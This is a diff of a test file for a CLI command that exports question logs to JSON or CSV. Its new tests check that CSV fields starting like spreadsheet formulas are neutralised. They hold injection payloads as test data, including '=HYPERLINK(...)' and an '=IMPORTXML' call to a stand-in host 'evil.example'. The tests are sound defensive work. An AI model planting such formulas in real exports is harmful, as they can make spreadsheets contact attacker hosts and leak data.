@@ -1,5 +1,5 @@
 // `askfolio log export` (task 13, docs/07-maintainer-cli.md §2.8). The command runs in-process
-// against the convex-test deployment of `@askfolio/state` (its test harness: the real
+// against the convex-test deployment of `@askfolio/state` (`@askfolio/state/testing`: the real
 // `question_log.exportPage` over an in-memory backend, seeded with rows), against fake callers
 // (calls recorded, failures, malformed pages), and through the real HTTP caller with a stubbed
 // `fetch` for the unreachable cases. No test calls a real deployment.
@@ -12,14 +12,16 @@ import {
   StateFunctionError,
   StateUnavailableError,
 } from "@askfolio/state";
-import { describe, expect, test } from "vitest";
-import { ipHash, questionLogRow, T0 } from "../../state/test/conformance/harness.js";
 import {
+  ipHash,
   makeConvex,
+  questionLogRow,
   SECRET,
+  T0,
   type TestConvex,
   testCaller,
-} from "../../state/test/convex/harness.js";
+} from "@askfolio/state/testing";
+import { describe, expect, test } from "vitest";
 import type { CliContext } from "../src/environment.js";
 import { CSV_HEADER, csvField, csvRecord } from "../src/log-export/csv.js";
 import { run } from "../src/main.js";
@@ -232,8 +234,31 @@ describe("CSV fields", () => {
     expect(csvField("a,b")).toBe('"a,b"');
     expect(csvField('say "x"')).toBe('"say ""x"""');
     expect(csvField("cr\ronly")).toBe('"cr\ronly"');
-    expect(csvField("=1+1")).toBe("=1+1");
     expect(csvField("")).toBe("");
+  });
+
+  test("text that starts like a formula gets a leading apostrophe and quotes (OWASP form)", () => {
+    expect(csvField("=1+1")).toBe(`"'=1+1"`);
+    expect(csvField('=HYPERLINK("http://x","y")')).toBe(`"'=HYPERLINK(""http://x"",""y"")"`);
+    expect(csvField("+33 6")).toBe(`"'+33 6"`);
+    expect(csvField("-1")).toBe(`"'-1"`);
+    expect(csvField("@SUM(A1)")).toBe(`"'@SUM(A1)"`);
+    expect(csvField("\tcmd")).toBe(`"'\tcmd"`);
+    expect(csvField("\rcmd")).toBe(`"'\rcmd"`);
+    // Only at the start, and only for text: numbers keep their sign.
+    expect(csvField("a=b")).toBe("a=b");
+    expect(csvField(-1)).toBe("-1");
+  });
+
+  test("a formula question is neutralised in CSV and stays raw in JSON", async () => {
+    const t = makeConvex();
+    const formula = '=IMPORTXML("http://evil.example/","//a")';
+    await seed(t, [questionLogRow(T0, { question: formula })]);
+    const csv = await exportLog(["--format", "csv"], { caller: testCaller(t) });
+    const [, record] = parseCsv(csv.stdout);
+    expect(record?.[QUESTION_LOG_COLUMNS.indexOf("question")]).toBe(`'${formula}`);
+    const json = await exportLog([], { caller: testCaller(t) });
+    expect((JSON.parse(json.stdout) as QuestionLogRow[])[0]?.question).toBe(formula);
   });
 
   test("JSON keeps the same values: null, booleans and the raw question", async () => {
@@ -385,6 +410,7 @@ describe("rows and pages are checked", () => {
       const result = await exportLog([], { caller });
       expect(result.code).toBe(1);
       expect(result.stdout).toBe("");
+      expect(result.stderr).toContain("returned a page of an unexpected shape");
       expect(result.stderr).not.toContain("203.0.113.7");
       expect(result.stderr).not.toContain("What did Jane build?");
     }
@@ -402,6 +428,7 @@ describe("rows and pages are checked", () => {
       const result = await exportLog([], { caller });
       expect(result.code, JSON.stringify(script)).toBe(1);
       expect(result.stdout).toBe("");
+      expect(result.stderr).toContain("returned a page of an unexpected shape");
     }
     // The first page was written: the second one, with the same cursor, stops the export.
     const { caller, calls } = scripted([
@@ -460,6 +487,13 @@ describe("flags", () => {
       expect(result.stdout).toBe("");
       expect(calls).toEqual([]);
     }
+    // --format is checked before the environment: reported even without ASKFOLIO_STATE_URL.
+    const env = await stateEnv();
+    delete env.ASKFOLIO_STATE_URL;
+    const early = await exportLog(["--format", "xml"], { caller: scripted([]).caller, env });
+    expect(early.code).toBe(2);
+    expect(early.stderr).toContain("--format must be json or csv");
+    expect(early.stderr).not.toContain("ASKFOLIO_STATE_URL");
     const bare = await cli(["log"], { cwd: await tempDir(), env: await stateEnv() });
     expect(bare.code).toBe(2);
     expect(bare.stderr).toContain("missing log subcommand");
@@ -483,7 +517,10 @@ describe("flags", () => {
 });
 
 describe("stdout", () => {
-  /** A stream whose writes ask to wait, then fail with `code` instead of draining. */
+  /**
+   * A stream whose writes ask to wait, then fail with the error `code` instead of draining, or
+   * close without an error (`"close"`).
+   */
   function failingStdout(
     code: string,
   ): EventEmitter & { write(chunk: string): boolean; chunks: string[] } {
@@ -493,7 +530,9 @@ describe("stdout", () => {
       write(chunk: string): boolean {
         chunks.push(chunk);
         setImmediate(() =>
-          stream.emit("error", Object.assign(new Error(`write ${code}`), { code })),
+          code === "close"
+            ? stream.emit("close")
+            : stream.emit("error", Object.assign(new Error(`write ${code}`), { code })),
         );
         return false;
       },
@@ -523,6 +562,16 @@ describe("stdout", () => {
 
   test("a reader that closes the pipe (EPIPE) stops the export quietly, exit 0", async () => {
     const stdout = failingStdout("EPIPE");
+    const { caller, calls } = threePages();
+    const result = await runWith(stdout, caller);
+    expect(result.code).toBe(0);
+    expect(result.stderr).toBe("");
+    expect(stdout.chunks).toEqual(["["]);
+    expect(calls).toHaveLength(1);
+  });
+
+  test("a stream closed without an error gets no more chunks, exit 0", async () => {
+    const stdout = failingStdout("close");
     const { caller, calls } = threePages();
     const result = await runWith(stdout, caller);
     expect(result.code).toBe(0);
